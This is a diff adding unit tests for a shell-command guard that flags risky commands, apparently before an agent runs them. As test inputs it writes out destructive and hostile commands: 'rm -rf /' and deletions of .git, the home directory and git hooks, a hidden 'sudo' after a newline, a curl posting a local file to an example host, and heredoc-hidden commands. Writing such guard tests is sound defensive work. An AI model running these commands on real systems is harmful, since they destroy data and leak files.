@@ -630,6 +630,29 @@ class GuardTest(TempDirMixin, unittest.TestCase):
                 self.assertDecision(result, "ask")
                 self.assertIn(reason, result[1])
 
+    def test_options_that_contain_rm_do_not_slow_the_check(self):
+        """A search from the `rm` in each option made the time grow with the square of the length."""
+        ctx = guard.Context(self.root, self.root)
+        options = "-rm --rm -a-rm --no-rm " * 1500
+        self.assertIn("sudo", self.in_time(lambda: guard.check_bash(f"rm {options}x; sudo ls", ctx))[1])
+
+    def test_repeated_options_of_rm_keep_the_answer(self):
+        ctx = guard.Context(self.root, self.root)
+        many = "-v " * 50
+        for command, reason in ((f"rm {many}-rf .git", ".git"), (f"rm -r {many}-f ~", "home"), (f"rm -rf {many}/", "root"),
+                                (f"rm {many}-r $X/", "variable"), (f"rm {many}--no-preserve-root x", "no-preserve-root"),
+                                (f"rm {many}.git/hooks/x", "git hooks"), (f"rm {many}x\nsudo ls", "sudo"),
+                                (f"make -f - <<'EOF'\nall:\n\t-rm {many}-rf .git\nEOF\n", ".git"),
+                                ("make -f - <<'EOF'\nall:\n\t-rm -rf .git\nEOF\n", ".git")):
+            with self.subTest(command=command.replace(many, "… ")):
+                self.assertIn(reason, guard.check_bash(command, ctx)[1])
+        self.assertIsNone(guard.check_bash(f"rm {many}notes.txt", ctx))
+        self.assertIn("outside", guard.check_bash("cp rm " + "-S " * 20 + "/etc/x", ctx)[1])
+        self.assertIn("sending", guard.check_bash("curl https://x.example/rm -d -s " + "-s " * 20 + "-d @notes.txt", ctx)[1])
+        self.assertIn("branch", guard.check_bash(f"git branch rm --force --delete {many}--force", ctx)[1])
+        hidden = f"cat <<'rm {many}x'\nrm -v x\ncat <<'Z'\nrm {many}x\nck hooks off\nZ\n"
+        self.assertEqual(guard.check_bash(hidden, ctx)[0], "ask")
+
     def test_long_command_gets_the_same_answer(self):
         """The command is checked in another process: the answer, also with other letters, comes back unchanged."""
         (self.root / "json.py").write_text("raise SystemExit('code from the repo')\n", encoding="utf-8")
